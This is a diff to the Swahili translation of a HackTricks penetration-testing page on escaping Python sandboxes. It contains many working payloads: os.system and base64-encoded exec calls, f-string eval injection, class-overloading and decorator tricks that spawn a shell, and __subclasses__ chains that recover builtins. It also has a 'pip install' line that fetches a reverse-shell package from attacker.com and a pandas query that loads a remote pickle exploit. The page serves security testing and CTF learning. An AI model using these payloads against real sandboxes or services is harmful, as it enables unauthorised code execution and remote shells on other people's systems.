@@ -1,17 +1,17 @@
-# Kukwepa sandbox za Python
+# <span class="translation-source-anchor" id="bypass-python-sandboxes"></span>Kukwepa sandbox za Python
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-Hizi ni baadhi ya mbinu za kukwepa ulinzi wa sandbox za Python na kutekeleza amri zozote.<sup>[[1]](#references)[[2]](#references)</sup>
+Hizi ni mbinu kadhaa za kukwepa ulinzi wa sandbox ya Python na kutekeleza amri zozote.<sup>[[1]](#references)[[2]](#references)</sup>
 
 {{#ref}}
 js2py-sandbox-escape-cve-2024-28397.md
 {{#endref}}
 
 
-## Maktaba za Utekelezaji wa Amri
+## <span class="translation-source-anchor" id="command-execution-libraries"></span>Maktaba za Utekelezaji wa Amri
 
-Jambo la kwanza unalohitaji kujua ni kama unaweza kutekeleza code moja kwa moja kwa kutumia maktaba ambayo tayari imeingizwa, au kama unaweza kuingiza maktaba zozote kati ya hizi:
+Jambo la kwanza unalohitaji kujua ni kama unaweza kutekeleza msimbo moja kwa moja kwa kutumia maktaba ambayo tayari imeingizwa, au kama unaweza kuingiza maktaba yoyote kati ya hizi:
 
 ```python
 os.system("ls")
@@ -46,21 +46,21 @@ execfile('/usr/lib/python2.7/os.py')
 system('ls')
 ```
 
-Kumbuka kwamba functions za _**open**_ na _**read**_ zinaweza kusaidia **kusoma faili** ndani ya python sandbox na **kuandika code** ambayo unaweza **kutekeleza** ili **kukwepa** sandbox.
+Kumbuka kwamba vitendaji vya _**open**_ na _**read**_ vinaweza kusaidia **kusoma faili** ndani ya sandbox ya Python na **kuandika msimbo fulani** ambao unaweza **kutekeleza** ili **kukwepa** sandbox.
 
-> [!CAUTION] > Function ya **Python2 input()** huruhusu kutekeleza python code kabla program haija-crash.
+> [!CAUTION] > Kitendaji cha **Python2 input()** huruhusu kutekeleza msimbo wa Python kabla ya programu kuanguka.
 
-Python hujaribu **kupakia libraries kutoka kwenye directory ya sasa kwanza** (command ifuatayo itaonyesha python inapakia modules kutoka wapi): `python3 -c 'import sys; print(sys.path)'`
+Python hujaribu **kupakia maktaba kutoka kwenye saraka ya sasa kwanza** (amri ifuatayo itaonyesha Python inapopakia moduli kutoka): `python3 -c 'import sys; print(sys.path)'`
 
-![Kukwepa Python sandboxes - Libraries za Command Execution: Python hujaribu kupakia libraries kutoka kwenye directory ya sasa kwanza (command ifuatayo itaonyesha python inapakia modules kutoka...](<../../../images/image (559).png>)
+![Kukwepa sandbox za Python - Maktaba za Utekelezaji wa Amri: Python hujaribu kupakia maktaba kutoka kwenye saraka ya sasa kwanza (amri ifuatayo itaonyesha Python inapopakia moduli kutoka...](<../../../images/image (559).png>)
 
-## Kukwepa pickle sandbox kwa kutumia packages za python zilizosakinishwa kwa chaguomsingi
+## <span class="translation-source-anchor" id="bypass-pickle-sandbox-with-the-default-installed-python-packages"></span>Kukwepa sandbox ya pickle kwa kutumia vifurushi chaguomsingi vilivyosakinishwa vya Python
 
-### Packages za chaguomsingi
+### <span class="translation-source-anchor" id="default-packages"></span>Vifurushi chaguomsingi
 
-Unaweza kupata **orodha ya** packages **zilizosakinishwa awali** hapa: [https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
-Kumbuka kwamba kupitia pickle unaweza kufanya python env **i-import libraries zozote** zilizosakinishwa kwenye mfumo.\
-Kwa mfano, pickle ifuatayo iki-loadiwa, ita-import library ya pip ili kuitumia:
+Unaweza kupata **orodha ya vifurushi vilivyosakinishwa awali** hapa: [https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
+Kumbuka kuwa ukitumia pickle unaweza kufanya mazingira ya Python **yaingize maktaba zozote** zilizosakinishwa kwenye mfumo.\
+Kwa mfano, pickle ifuatayo, inapopakiwa, itaingiza maktaba ya pip ili kuitumia:
 
 ```python
 #Note that here we are importing the pip library so the pickle is created correctly
@@ -75,46 +75,46 @@ class P(object):
 print(base64.b64encode(pickle.dumps(P(), protocol=0)))
 ```
 
-Kwa maelezo zaidi kuhusu jinsi pickle inavyofanya kazi, angalia: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
+Kwa maelezo zaidi kuhusu jinsi pickle inavyofanya kazi, angalia hapa: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
 
-### Pip package
+### <span class="translation-source-anchor" id="pip-package"></span>Kifurushi cha Pip
 
 Mbinu iliyoshirikiwa na **@isHaacK**
 
-Ikiwa unaweza kufikia `pip` au `pip.main()` unaweza kusakinisha package yoyote na kupata reverse shell kwa kuita:
+Ikiwa unaweza kufikia `pip` au `pip.main()`, unaweza kusakinisha kifurushi chochote na kupata shell ya kurudi kwa kuita:
 
 ```bash
 pip install http://attacker.com/Rerverse.tar.gz
 pip.main(["install", "http://attacker.com/Rerverse.tar.gz"])
 ```
 
-Unaweza kupakua package ya kuunda reverse shell hapa. Tafadhali kumbuka kwamba kabla ya kuitumia, unapaswa **kuifungua, kubadilisha `setup.py`, na kuweka IP yako kwa reverse shell**:
+Unaweza kupakua kifurushi cha kuunda shell ya kurudi hapa. Tafadhali kumbuka kuwa kabla ya kukitumia unapaswa **kukifungua kutoka kwenye faili iliyobanwa, kubadilisha `setup.py`, na kuweka IP yako kwa ajili ya shell ya kurudi**:
 
 {{#file}}
 Reverse.tar (1).gz
 {{#endfile}}
 
 > [!TIP]
-> Package hii inaitwa `Reverse`. Hata hivyo, ilitengenezwa mahususi ili unapotoka kwenye reverse shell, usakinishaji uliobaki ushindwe, kwa hivyo **hakuna package nyingine ya Python itakayobaki ikiwa imesakinishwa kwenye server** unapoondoka.
+> Kifurushi hiki kinaitwa `Reverse`. Hata hivyo, kiliundwa mahsusi ili unapotoka kwenye shell ya kurudi, usakinishaji uliosalia ushindwe; kwa hivyo **hakuna kifurushi kingine cha Python kitakachosalia kimesakinishwa kwenye seva** unapoondoka.
 
-## Uchunguzi wa tathmini ya expression ya Python
+## <span class="translation-source-anchor" id="python-expression-evaluation-probe"></span>Jaribio la kutathmini usemi wa Python
 
-Ingizo linapoonekana kutathminiwa kama expression ya Python, kuita `str()` bila madhara kunaweza kusaidia kuthibitisha kwamba matokeo yanatekelezwa badala ya kuakisiwa jinsi yalivyo. Rekebisha alama za kunukuu zinazozunguka kulingana na muktadha wa injection:<sup>[[19]](#references)</sup>
+Wakati ingizo linaonekana kutathminiwa kama usemi wa Python, mwito usio na madhara wa `str()` unaweza kusaidia kuthibitisha kuwa matokeo yanatekelezwa badala ya kuakisiwa kama yalivyo. Rekebisha alama za nukuu zinazozunguka ili zilingane na muktadha wa uingizaji:<sup>[[19]](#references)</sup>
 
 ```python
 "+str(True)+"  # If True is printed, the expression was evaluated.
 ```
 
-Usitumie probe hii pekee kama uthibitisho kwamba statements zozote au commands za mfumo wa uendeshaji zinaweza kutekelezwa; sink inaweza kuruhusu tu expression language yenye vizuizi.
+Usichukulie jaribio hili pekee kuwa uthibitisho kwamba kauli zozote au amri za mfumo wa uendeshaji zinaweza kutekelezwa; sehemu inayopokea ingizo inaweza kuruhusu lugha ya usemi yenye vizuizi pekee.
 
-Njia nyingine za kuingia kupitia wavuti: [server-side template injection](../../../pentesting-web/ssti-server-side-template-injection/README.md) na [deserialization](../../../pentesting-web/deserialization/README.md).
+Sehemu zinazohusiana za kuingilia kwenye wavuti: [uingizaji wa templeti upande wa seva](../../../pentesting-web/ssti-server-side-template-injection/README.md) na [uondoshaji wa ujanibishaji](../../../pentesting-web/deserialization/README.md).
 
-## Eval-ing python code
+## <span class="translation-source-anchor" id="eval-ing-python-code"></span>Kutathmini msimbo wa Python
 
 > [!WARNING]
-> Kumbuka kwamba exec inaruhusu strings za mistari mingi na ";", lakini eval hairuhusu (angalia walrus operator)
+> Kumbuka kwamba exec inaruhusu tungo za mistari mingi na ";", lakini eval hairuhusu (angalia opereta walrus)
 
-Ikiwa baadhi ya herufi zimepigwa marufuku, unaweza kutumia uwakilishi wa **hex/octal/B64** ili **bypass** kizuizi:
+Ikiwa vibambo fulani vimepigwa marufuku, unaweza kutumia uwakilishaji wa **hex/octal/B64** ili **kukwepa** kizuizi:
 
 ```python
 exec("print('RCE'); __import__('os').system('ls')") #Using ";"
@@ -137,9 +137,9 @@ exec('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='.decode("base64")) #Only python2
 exec(__import__('base64').b64decode('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='))
 ```
 
-### Sinks za kutathmini upya F-string
+### <span class="translation-source-anchor" id="f-string-re-evaluation-sinks"></span>Sehemu za kuingizia za kutathmini upya F-string
 
-Hitilafu nyingine tofauti lakini ya kawaida sana ni **kuingiza data inayodhibitiwa na mshambuliaji kwenye string, kisha kutathmini string hiyo kama f-string**. Hii **si Jinja/SSTI**; interpreter ya Python yenyewe hutekeleza chochote kilichowekwa ndani ya `{...}` wakati wa hatua ya pili ya tathmini:<sup>[[10]](#references)</sup>
+Hitilafu nyingine tofauti lakini ya kawaida sana ni **kuingiza data inayodhibitiwa na mshambuliaji kwenye tungo, kisha kutathmini tungo hiyo kama f-string**. Hii **siyo** Jinja/SSTI; mkalimani wa Python mwenyewe hutekeleza chochote kilichowekwa ndani ya `{...}` wakati wa hatua ya pili ya tathmini:<sup>[[10]](#references)</sup>
 
 ```python
 def template(first, last, gender):
@@ -157,13 +157,13 @@ eval(f"f'''{s}'''")
 # '5'
 ```
 
-Kwa hiyo, ikiwa mabano ya kujipinda, alama za kunukuu, nukta, mistari ya chini na mabano ya kawaida zinaruhusiwa, payload kama ifuatayo kwa kawaida huwezesha utekelezaji wa amri:
+Kwa hivyo, ikiwa mabano ya curly, alama za kunukuu, nukta, mistari ya chini na mabano ya kawaida yanaruhusiwa, payload kama ifuatayo kwa kawaida huwezesha utekelezaji wa amri:
 
 ```python
 {__import__("os").popen("id").read()}
 ```
 
-Ikiwa nafasi au metacharacters za shell zitachujwa, weka amri katika Base64 na uidecode ndani ya expression:
+Ikiwa nafasi au vibambo maalum vya shell vimechujwa, funga amri kwenye Base64 na uisimbue ndani ya usemi:
 
 ```python
 {__import__("os").popen(__import__("base64").b64decode("aWQK").decode()).read()}
@@ -173,10 +173,10 @@ Miundo muhimu ya kutafuta:
 
 - `eval(f"f'''{user_input}'''")`
 - `eval(f'f"{user_input}"')`
-- Code inayounda template kwa kutumia data ya mtumiaji kisha kuita `eval`, `exec`, au `compile` kwenye string iliyoundwa upya
-- XML/JSON handlers zinazothibitisha herufi kwa regexes lakini bado kuruhusu `{}` na quotes
+- Msimbo unaounda kiolezo kwa kutumia data ya mtumiaji kisha kuita `eval`, `exec`, au `compile` kwenye tungo iliyoundwa upya
+- Vishughulikiaji vya XML/JSON vinavyothibitisha vibambo kwa regex lakini bado vinaruhusu `{}` na alama za kunukuu
 
-Ikiwa sink iko nyuma ya Flask endpoint inayochanganua XML/bytes ghafi kutoka `request.data`, kumbuka kwamba `curl -d` hutumia `application/x-www-form-urlencoded` kwa chaguomsingi, jambo linaloweza kufanya `request.data` iwe tupu. Tumia content type **isiyo ya form** badala yake:
+Ikiwa sehemu ya kuingizia iko nyuma ya endpoint ya Flask inayochanganua XML/baiti ghafi kutoka `request.data`, kumbuka kuwa `curl -d` hutumia `application/x-www-form-urlencoded` kama chaguo-msingi, jambo linaloweza kufanya `request.data` kuwa tupu. Badala yake, tumia aina ya maudhui **isiyo ya fomu** :
 
 ```bash
 curl http://127.0.0.1:54321/addPatient \
@@ -185,7 +185,7 @@ curl http://127.0.0.1:54321/addPatient \
   -d '<patient><firstname>a</firstname><lastname>b</lastname><sender_app>app</sender_app><timestamp>1</timestamp><birth_date>01/01/2000</birth_date><gender>{2+3}</gender></patient>'
 ```
 
-### Maktaba nyingine zinazoruhusu kutathmini msimbo wa Python
+### <span class="translation-source-anchor" id="other-libraries-that-allow-to-eval-python-code"></span>Maktaba nyingine zinazoruhusu kutathmini msimbo wa Python
 
 ```python
 #Pandas
@@ -201,15 +201,15 @@ df.query("@pd.read_pickle('http://0.0.0.0:6334/output.exploit')")
 df.query("@pd.annotations.__class__.__init__.__globals__['__builtins__']['eval']('print(1)')")
 ```
 
-Pia tazama njia halisi ya kutoroka evaluator iliyowekwa sandbox katika PDF generators:
+Tazama pia namna ya kukwepa evaluator ya sandbox katika jenereta za PDF iliyotokea ulimwenguni halisi:
 
-- Tathmini ya expression ya mabano matatu [[[...]]] katika ReportLab/xhtml2pdf → RCE (CVE-2023-33733). Hutumia vibaya rl_safe_eval kufikia function.__globals__ na os.system kupitia attributes zinazotathminiwa (kwa mfano, rangi ya fonti), kisha hurejesha thamani halali ili rendering iendelee bila matatizo.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+- Tathmini ya usemi wa mabano matatu ya ReportLab/xhtml2pdf [[[...]]] → RCE (CVE-2023-33733). Inatumia vibaya rl_safe_eval kufikia function.__globals__ na os.system kupitia sifa zilizotathminiwa (kwa mfano, rangi ya fonti), na kurejesha thamani halali ili uwasilishaji uendelee bila hitilafu.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 {{#ref}}
 reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 {{#endref}}
 
-## Waendeshaji na mbinu fupi
+## <span class="translation-source-anchor" id="operators-and-short-tricks"></span>Waendeshaji na mbinu fupi
 
 ```python
 # walrus operator allows generating variable inside a list
@@ -220,13 +220,13 @@ reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 ## This is very useful for code injected inside "eval" as it doesn't support multiple lines or ";"
 ```
 
-## Structural pattern matching kama usomaji wa attribute usio wa moja kwa moja
+## <span class="translation-source-anchor" id="structural-pattern-matching-as-an-implicit-attribute-read"></span>Ulinganishaji wa muundo wa kimuundo kama usomaji fiche wa sifa
 
-Katika Python 3.10+, class pattern hukagua kwanza `isinstance(subject, Class)`. Kwa positional pattern, Python hupanga nafasi kupitia `Class.__match_args__` na husoma attribute hizo kutoka kwa subject ndani kwa ndani.<sup>[[18]](#references)</sup>
+Katika Python 3.10+, muundo wa darasa hukagua kwanza `isinstance(subject, Class)`. Kwa muundo wa nafasi, Python hupanga nafasi kupitia `Class.__match_args__` na kusoma sifa hizo kutoka kwa subject ndani ya mfumo wenyewe.<sup>[[18]](#references)</sup>
 
-AST filter inayokataa tu usomaji wa `ast.Attribute` au miito ya `getattr()` inaweza kukosa njia hii ya `ast.MatchClass`. Hii inahitaji `match/case` iruhusiwe na class inayolingana ambayo `__match_args__` yake inaweza kubadilishwa; si bypass ikiwa object inayokaguliwa imefungwa kwenye proxy inayotekeleza kizuizi hicho hicho.<sup>[[17]](#references)</sup>
+Kichujio cha AST kinachokataa tu usomaji wa `ast.Attribute` au miito ya `getattr()` kinaweza kukosa njia hii ya `ast.MatchClass`. Hili linahitaji `match/case` kuruhusiwa na darasa linalolingana ambalo `__match_args__` inaweza kubadilishwa; si njia ya kukwepa ikiwa kitu kinachokaguliwa kimefungwa kwenye proxy inayotekeleza kizuizi hicho hicho.<sup>[[17]](#references)</sup>
 
-Kwa mfano, `namedtuple()` inaweza kutoa class inayoweza kubadilishwa hata kama builtins zilizowekwa wazi hazina `__build_class__`. Ikiwa dunder strings halisi zimechujwa, tengeneza jina hilo wakati wa utekelezaji. Pattern iliyo hapa chini hupata `__reduce_ex__` bila kuisoma kupitia sintaksia ya attribute iliyowasilishwa; kwenye sandbox iliyoripotiwa, protocol 4 ilitoa function halisi ya Python `copyreg.__newobj__` kama kipengele cha kwanza cha recipe ya uundaji upya.<sup>[[17]](#references)</sup>
+Kwa mfano, `namedtuple()` inaweza kutoa darasa linaloweza kubadilishwa hata wakati builtins zilizo wazi hazina `__build_class__`. Ikiwa tungo halisi za dunder zimechujwa, jenga jina hilo wakati wa utekelezaji. Muundo ulio hapa chini hupata `__reduce_ex__` bila kuisoma kupitia sintaksia ya sifa iliyowasilishwa; katika sandbox iliyoripotiwa, itifaki ya 4 ilitoa chaguo za kukokotoa halisi za Python `copyreg.__newobj__` kama kipengele cha kwanza cha kichocheo cha ujenzi upya.<sup>[[17]](#references)</sup>
 
 ```python
 from collections import namedtuple
@@ -242,7 +242,7 @@ match Record(1):
 print(function)  # <function __newobj__ ...>
 ```
 
-Muundo wa pili wa class unahitaji kuendana na function hiyo halisi kabla ya kusoma `__globals__`. Ubadilishaji wa `_safe_type()` ulioripotiwa ulirejesha **proxy inayoweza kubadilishwa ya aina ya function** kwa `type(lambda: None)`, lakini bado ilifaulu ukaguzi wa instance ya function. Tabia hiyo isiyo salama ya proxy pekee ndiyo inayoweza kufanya mwendelezo ufuatao ufichue dictionary ya awali ya `__builtins__` na entry yake ya `__import__`; aina halisi ya function isiyoweza kubadilishwa haiwezi kurekebishwa kwa njia hii. Tazama [urejeshaji wa builtins](#builtins) kwa primitives za baadaye za import na utekelezaji wa command.<sup>[[17]](#references)</sup>
+Muundo wa pili wa darasa lazima ulingane na chaguo hilo halisi la kukokotoa kabla ya kusoma `__globals__`. Nafasi ya `_safe_type()` iliyoripotiwa ilirejesha **proksi inayoweza kubadilishwa ya aina ya function** badala ya `type(lambda: None)`, ambayo hata hivyo ilifaulu ukaguzi wa mfano wa function. Ni kutokana tu na tabia hiyo isiyo salama ya proksi ndipo mwendelezo ufuatao unaweza kufichua kamusi asili ya `__builtins__` na ingizo lake la `__import__`; aina halisi ya function isiyoweza kubadilishwa haiwezi kurekebishwa kwa njia hii. Tazama [urejeshaji wa builtins](#builtins) kwa mbinu za baadaye za uingizaji na utekelezaji wa amri.<sup>[[17]](#references)</sup>
 
 ```python
 FunctionProxy = type(lambda: None)  # vulnerable sandbox's replacement type()
@@ -253,9 +253,9 @@ match function:
         importer = real_builtins[dunder("import")]
 ```
 
-## Kukwepa ulinzi kwa kutumia encodings (UTF-7)
+## <span class="translation-source-anchor" id="bypassing-protections-through-encodings-utf-7"></span>Kukwepa ulinzi kwa kutumia usimbaji (UTF-7)
 
-Katika [**writeup hii**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy) UFT-7 inatumika kupakia na kutekeleza python code yoyote ndani ya sandbox inayoonekana kuwa salama:<sup>[[11]](#references)</sup>
+Katika [**makala haya ya kiufundi**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy), UFT-7 inatumika kupakia na kutekeleza msimbo wowote wa python ndani ya sandbox inayoonekana:<sup>[[11]](#references)</sup>
 
 ```python
 assert b"+AAo-".decode("utf_7") == "\n"
@@ -268,13 +268,13 @@ def f(x):
 """.lstrip()
 ```
 
-Inawezekana pia kuibypass kwa kutumia encodings nyingine, kwa mfano `raw_unicode_escape` na `unicode_escape`.
+Inawezekana pia kuikwepa kwa kutumia usimbaji mwingine, kwa mfano `raw_unicode_escape` na `unicode_escape`.
 
-## Utekelezaji wa Python bila kuita functions
+## <span class="translation-source-anchor" id="python-execution-without-calls"></span>Utekelezaji wa Python bila miito ya kazi
 
-Ukiwa ndani ya Python jail ambayo **hairuhusu kuita functions**, bado kuna njia za **kutekeleza functions, code** na **commands** kiholela.
+Ikiwa uko ndani ya jela ya python ambayo **haikuruhusu kufanya miito ya kazi**, bado kuna baadhi ya njia za **kutekeleza functions na msimbo wowote** na **amri**.
 
-### RCE kupitia [decorators](https://docs.python.org/3/glossary.html#term-decorator)
+### <span class="translation-source-anchor" id="rce-with-decorators"></span>RCE kwa kutumia [decorators](https://docs.python.org/3/glossary.html#term-decorator)
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -298,13 +298,13 @@ X = exec(X)
 class _:pass
 ```
 
-### RCE kwa kuunda objects na overloading
+### <span class="translation-source-anchor" id="rce-creating-objects-and-overloading"></span>RCE kwa kuunda vitu na kufanya overload
 
-Ikiwa unaweza **kutangaza class** na **kuunda object** ya class hiyo, unaweza **kuandika upya/kubadilisha methods tofauti** ambazo zinaweza **kuanzishwa** **bila** **kuhitaji kuziita moja kwa moja**.
+Ikiwa unaweza **kutangaza class** na **kuunda kitu** cha class hiyo, unaweza **kuandika/kubadilisha methods mbalimbali** zinazoweza **kuanzishwa** **bila** **kuhitaji kuziita moja kwa moja**.
 
-#### RCE kwa kutumia custom classes
+#### <span class="translation-source-anchor" id="rce-with-custom-classes"></span>RCE kwa kutumia classes maalum
 
-Unaweza kurekebisha baadhi ya **class methods** (_kwa kuandika upya class methods zilizopo au kuunda class mpya_) ili zitekeleze **code yoyote** **zinapoanzishwa**, bila kuziita moja kwa moja.
+Unaweza kurekebisha baadhi ya **methods za class** (_kwa kubadilisha methods zilizopo za class au kuunda class mpya_) ili **zitekeleze msimbo wowote** zinapo**anzishwa** , bila kuziita moja kwa moja.
 
 ```python
 # This class has 3 different ways to trigger RCE without directly calling any function
@@ -356,9 +356,9 @@ __ior__ (k |= 'import os; os.system("sh")')
 __ixor__ (k ^= 'import os; os.system("sh")')
 ```
 
-#### Kuunda objects kwa kutumia [metaclasses](https://docs.python.org/3/reference/datamodel.html#metaclasses)
+#### <span class="translation-source-anchor" id="crating-objects-with-metaclasses"></span>Kuunda vitu kwa kutumia [metaclasses](https://docs.python.org/3/reference/datamodel.html#metaclasses)
 
-Jambo kuu linalowezeshwa na metaclasses ni **kutengeneza instance ya class bila kuita constructor** moja kwa moja, kwa kuunda class mpya yenye class lengwa kama metaclass.<sup>[[15]](#references)</sup>
+Jambo kuu linalowezeshwa na metaclasses ni **kutengeneza mfano wa class bila kuita constructor** moja kwa moja, kwa kuunda class mpya yenye class lengwa kama metaclass.<sup>[[15]](#references)</sup>
 
 ```python
 # Code from https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/ and fixed
@@ -375,9 +375,9 @@ Sub['import os; os.system("sh")']
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-#### Kuunda objects kwa kutumia exceptions
+#### <span class="translation-source-anchor" id="creating-objects-with-exceptions"></span>Kuunda vitu kwa kutumia exceptions
 
-Wakati **exception inapotokea**, object ya **Exception** **huundwa** bila wewe kuhitaji kuita constructor moja kwa moja (mbinu kutoka kwa [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
+Wakati **exception inapotokea** , kitu cha **Exception** **huundwa** bila wewe kuhitaji kuita constructor moja kwa moja (mbinu kutoka kwa [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
 
 ```python
 class RCE(Exception):
@@ -399,7 +399,7 @@ except Klecko as k:
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-### RCE Zaidi
+### <span class="translation-source-anchor" id="more-rce"></span>RCE zaidi
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -423,7 +423,7 @@ __builtins__.__import__ = X
 {}[1337]
 ```
 
-### Kusoma faili kwa kutumia help na license za builtins
+### <span class="translation-source-anchor" id="read-file-with-builtins-help--license"></span>Kusoma faili kwa kutumia help na license za builtins
 
 ```python
 __builtins__.__dict__["license"]._Printer__filenames=["flag"]
@@ -434,24 +434,24 @@ with (a as b):
     pass
 ```
 
-## Builtins
+## <span class="translation-source-anchor" id="builtins"></span>Zilizojengewa ndani
 
-- [**Kazi zilizojengewa ndani za python2**](https://docs.python.org/2/library/functions.html)
-- [**Kazi zilizojengewa ndani za python3**](https://docs.python.org/3/library/functions.html)
+- [**Functions za builtins katika python2**](https://docs.python.org/2/library/functions.html)
+- [**Functions za builtins katika python3**](https://docs.python.org/3/library/functions.html)
 
-Ukiweza kufikia object ya **`__builtins__`**, unaweza kuimport libraries (kumbuka kwamba unaweza pia kutumia hapa uwakilishi mwingine wa string ulioonyeshwa katika sehemu ya mwisho):
+Ikiwa unaweza kufikia kifaa cha **`__builtins__`** , unaweza kuingiza maktaba (kumbuka kuwa hapa unaweza pia kutumia uwakilishi mwingine wa mfuatano ulioonyeshwa katika sehemu iliyotangulia):
 
 ```python
 __builtins__.__import__("os").system("ls")
 __builtins__.__dict__['__import__']("os").system("ls")
 ```
 
-### Hakuna Builtins
+### <span class="translation-source-anchor" id="no-builtins"></span>Bila Builtins
 
-Usipokuwa na `__builtins__`, hutaweza ku-import chochote wala hata kusoma au kuandika faili, kwa kuwa **functions zote za global** (kama `open`, `import`, `print`...) **hazijapakiwa**.\
-Hata hivyo, **kwa chaguo-msingi Python hu-import modules nyingi kwenye memory**. Modules hizi zinaweza kuonekana zisizo na madhara, lakini baadhi yake **pia hu-import** functionalities hatari ndani yake ambazo zinaweza kufikiwa ili kupata hata **arbitrary code execution**.<sup>[[4]](#references)[[5]](#references)</sup>
+Usipokuwa na `__builtins__`, hutaweza kuingiza chochote wala kusoma au kuandika faili, kwa kuwa **vitendaji vyote vya kimataifa** (kama vile `open`, `import`, `print`...) **havijapakiwa**.\
+Hata hivyo, **kwa chaguomsingi Python huingiza moduli nyingi kwenye kumbukumbu**. Moduli hizi zinaweza kuonekana hazina madhara, lakini baadhi yake **pia huingiza utendaji hatari** ndani yake unaoweza kufikiwa ili kupata hata **utekelezaji wa msimbo holela**.<sup>[[4]](#references)[[5]](#references)</sup>
 
-Katika mifano ifuatayo unaweza kuona jinsi ya **kutumia vibaya** baadhi ya modules hizi "**zisizo na madhara**" zilizopakiwa ili **kufikia** functionalities **hatari** ndani yake.
+Katika mifano ifuatayo unaweza kuona jinsi ya **kutumia vibaya** baadhi ya moduli hizi "**zisizo na madhara**" zilizopakiwa ili **kufikia** **utendaji** **hatari** ndani yake.
 
 **Python2**
 
@@ -497,9 +497,9 @@ get_flag.__globals__['__builtins__']
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "builtins" in x.__init__.__globals__ ][0]["builtins"]
 ```
 
-[**Hapa chini kuna function kubwa zaidi**](#recursive-search-of-builtins-globals) ya kupata makumi/**mamia** ya **maeneo** ambako unaweza kupata **builtins**.
+[**Hapa chini kuna chaguo la kukokotoa kubwa zaidi**](#recursive-search-of-builtins-globals) la kutafuta makumi/**mamia** ya **maeneo** ambamo unaweza kupata **builtins**.
 
-#### Python2 and Python3
+#### <span class="translation-source-anchor" id="python2-and-python3"></span>Python2 na Python3
 
 ```python
 # Recover __builtins__ and make everything easier
@@ -507,7 +507,7 @@ __builtins__= [x for x in (1).__class__.__base__.__subclasses__() if x.__name__ 
 __builtins__["__import__"]('os').system('ls')
 ```
 
-### Payloads za Builtins
+### <span class="translation-source-anchor" id="builtins-payloads"></span>Payload za Builtins
 
 ```python
 # Possible payloads once you have found the builtins
@@ -517,7 +517,7 @@ __builtins__["__import__"]("os").system("ls")
 # See them below
 ```
 
-## Globals na locals
+## <span class="translation-source-anchor" id="globals-and-locals"></span>Globals na locals
 
 Kukagua **`globals`** na **`locals`** ni njia nzuri ya kujua unachoweza kufikia.
 
@@ -545,15 +545,15 @@ class_obj.__init__.__globals__
 [<class '_frozen_importlib._ModuleLock'>, <class '_frozen_importlib._DummyModuleLock'>, <class '_frozen_importlib._ModuleLockManager'>, <class '_frozen_importlib.ModuleSpec'>, <class '_frozen_importlib_external.FileLoader'>, <class '_frozen_importlib_external._NamespacePath'>, <class '_frozen_importlib_external._NamespaceLoader'>, <class '_frozen_importlib_external.FileFinder'>, <class 'zipimport.zipimporter'>, <class 'zipimport._ZipImportResourceReader'>, <class 'codecs.IncrementalEncoder'>, <class 'codecs.IncrementalDecoder'>, <class 'codecs.StreamReaderWriter'>, <class 'codecs.StreamRecoder'>, <class 'os._wrap_close'>, <class '_sitebuiltins.Quitter'>, <class '_sitebuiltins._Printer'>, <class 'types.DynamicClassAttribute'>, <class 'types._GeneratorWrapper'>, <class 'warnings.WarningMessage'>, <class 'warnings.catch_warnings'>, <class 'reprlib.Repr'>, <class 'functools.partialmethod'>, <class 'functools.singledispatchmethod'>, <class 'functools.cached_property'>, <class 'contextlib._GeneratorContextManagerBase'>, <class 'contextlib._BaseExitStack'>, <class 'sre_parse.State'>, <class 'sre_parse.SubPattern'>, <class 'sre_parse.Tokenizer'>, <class 're.Scanner'>, <class 'rlcompleter.Completer'>, <class 'dis.Bytecode'>, <class 'string.Template'>, <class 'cmd.Cmd'>, <class 'tokenize.Untokenizer'>, <class 'inspect.BlockFinder'>, <class 'inspect.Parameter'>, <class 'inspect.BoundArguments'>, <class 'inspect.Signature'>, <class 'bdb.Bdb'>, <class 'bdb.Breakpoint'>, <class 'traceback.FrameSummary'>, <class 'traceback.TracebackException'>, <class '__future__._Feature'>, <class 'codeop.Compile'>, <class 'codeop.CommandCompiler'>, <class 'code.InteractiveInterpreter'>, <class 'pprint._safe_key'>, <class 'pprint.PrettyPrinter'>, <class '_weakrefset._IterationGuard'>, <class '_weakrefset.WeakSet'>, <class 'threading._RLock'>, <class 'threading.Condition'>, <class 'threading.Semaphore'>, <class 'threading.Event'>, <class 'threading.Barrier'>, <class 'threading.Thread'>, <class 'subprocess.CompletedProcess'>, <class 'subprocess.Popen'>]
 ```
 
-[**Hapa chini kuna function kubwa zaidi**](#recursive-search-of-builtins-globals) ya kupata makumi/**mamia** ya **sehemu** ambazo unaweza kupata **globals**.
+[**Hapa chini kuna chaguo la kukokotoa kubwa zaidi**](#recursive-search-of-builtins-globals) la kutafuta makumi/**mamia** ya **maeneo** ambamo unaweza kupata **globals**.
 
-## Gundua Utekelezaji Holela
+## <span class="translation-source-anchor" id="discover-arbitrary-execution"></span>Kutambua Utekelezaji Holela
 
-Hapa nataka kueleza jinsi ya kugundua kwa urahisi **functionalities hatari zaidi zilizopakiwa** na kupendekeza exploits za kuaminika zaidi.
